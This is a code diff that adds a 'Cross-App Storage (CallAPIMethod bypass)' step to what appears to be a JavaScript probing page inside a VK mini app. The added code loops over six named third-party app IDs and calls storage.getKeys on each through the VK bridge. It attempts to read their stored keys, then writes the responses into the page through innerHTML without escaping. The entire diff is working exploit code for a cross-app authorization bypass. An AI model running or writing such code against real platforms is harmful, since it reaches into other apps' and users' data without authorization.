@@ -186,6 +186,42 @@
         }, i * 500);
       });
     }, delay + 1000);
+
+    // Cross-app storage test via CallAPIMethod bypass
+    setTimeout(function(){
+      var h2 = document.createElement('h2');
+      h2.textContent = '6. Cross-App Storage (CallAPIMethod bypass)';
+      h2.style.color='#ff9db2';
+      document.body.appendChild(h2);
+      var tbl = document.createElement('table');
+      tbl.innerHTML = '<tr><th>Target App</th><th>ID</th><th>Status</th><th>Keys/Data</th></tr>';
+      document.body.appendChild(tbl);
+
+      var apps = [
+        {id:'7539087',name:'steps'},
+        {id:'8228680',name:'workout'},
+        {id:'51469688',name:'activity_bank'},
+        {id:'6703670',name:'sandbox'},
+        {id:'6722068',name:'internal_sandbox'},
+        {id:'7786561',name:'pets'}
+      ];
+      apps.forEach(function(app, i){
+        setTimeout(function(){
+          if(!bridge||!bridge.send) return;
+          bridge.send('VKWebAppCallAPIMethod',{
+            method:'storage.getKeys',
+            params:{app_id:app.id,count:'100',v:'5.199'}
+          }).then(function(r){
+            var keys = r.response || [];
+            tbl.innerHTML += '<tr><td>'+app.name+'</td><td>'+app.id+'</td><td class="ok">'+keys.length+' keys</td><td class="data">'+JSON.stringify(keys)+'</td></tr>';
+            log('XAPP '+app.name+': '+keys.length+' keys');
+          }).catch(function(e){
+            tbl.innerHTML += '<tr><td>'+app.name+'</td><td>'+app.id+'</td><td class="err">ERR</td><td class="data">'+JSON.stringify(e)+'</td></tr>';
+            log('XAPP '+app.name+' err: '+JSON.stringify(e));
+          });
+        }, i * 600);
+      });
+    }, delay + 3000);
   }
 
   setTimeout(fire, 600);
